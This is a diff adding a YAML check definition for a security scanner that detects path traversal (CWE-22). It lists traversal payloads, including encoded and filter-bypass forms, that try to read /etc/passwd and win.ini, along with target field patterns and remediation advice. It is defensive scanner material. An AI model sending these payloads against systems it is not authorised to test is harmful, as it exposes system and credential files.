@@ -1,0 +1,58 @@
+schema_version: 2
+id: path-traversal
+name: Path Traversal
+category: file-handling
+check: path_traversal
+severity: high
+confidence: certain
+description: >-
+  Detects path / directory traversal where user input selects a file path. The
+  path_traversal check sends traversal sequences for a well-known OS file and
+  confirms the finding only when a signature of that file's contents appears in
+  the attack response and is absent from the baseline (for example the
+  "root:x:0:0:" prefix of /etc/passwd, or the "[fonts]" section of win.ini).
+cwe:
+  - CWE-22
+owasp:
+  - "API8:2023 Security Misconfiguration"
+  - "A01:2021 Broken Access Control"
+targets:
+  locations: [query, body, path]
+  json_types: [string]
+  fields:
+    - "*file*"
+    - "*path*"
+    - "*dir*"
+    - "*doc*"
+    - "*page*"
+    - "*template*"
+    - "*download*"
+    - "*name*"
+    - "*folder*"
+    - "*include*"
+# Read-only traversal to canonical, universally present files. Encoded variants
+# are ordered after the plain forms so intensity=low keeps the highest-signal
+# probes. No write/delete semantics.
+payloads:
+  - value: "../../../../../../etc/passwd"
+    description: POSIX traversal to /etc/passwd.
+  - value: "..\\..\\..\\..\\..\\..\\windows\\win.ini"
+    description: Windows traversal to win.ini.
+  - value: "....//....//....//....//etc/passwd"
+    description: Nested-dot filter-bypass traversal.
+  - value: "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"
+    description: URL-encoded traversal.
+  - value: "..%252f..%252f..%252f..%252fetc/passwd"
+    description: Double-URL-encoded traversal.
+  - value: "/etc/passwd"
+    description: Absolute-path probe (no traversal).
+remediation: >-
+  Do not pass user input into file-system paths. Map requests to files through
+  an allowlist or an opaque identifier, resolve the final path to its canonical
+  form and verify it stays within the intended base directory, and reject any
+  input containing path separators, "..", null bytes or encoded equivalents.
+references:
+  - "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Prevention_Cheat_Sheet.html"
+  - "https://portswigger.net/web-security/file-path-traversal"
+  - "https://owasp.org/API-Security/editions/2023/en/0xa8-security-misconfiguration/"
+tags: [file-handling, path-traversal, lfi, owasp-api8]
